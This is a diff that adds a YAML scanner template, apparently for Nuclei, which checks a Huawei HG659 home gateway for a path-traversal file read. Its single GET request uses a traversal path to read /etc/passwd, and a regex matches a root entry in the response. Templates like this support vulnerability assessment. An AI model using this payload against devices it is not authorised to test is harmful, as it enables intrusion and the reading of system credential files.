@@ -1,0 +1,21 @@
+id: huawei-home-gateway-hg659-fileread
+info:
+  name: 'huawei-home-gateway-hg659-fileread'
+  author: xlens
+  severity: medium
+  reference:
+  - https://poc.shuziguanxing.com/#/publicIssueInfo#issueId=4210
+  tags: xlens-seed
+http:
+- method: GET
+  path:
+  - '{{BaseURL}}/lib///....//....//....//....//....//....//....//....//etc//passwd'
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: regex
+    part: body
+    regex:
+    - 'root:[x*]:0:0:'
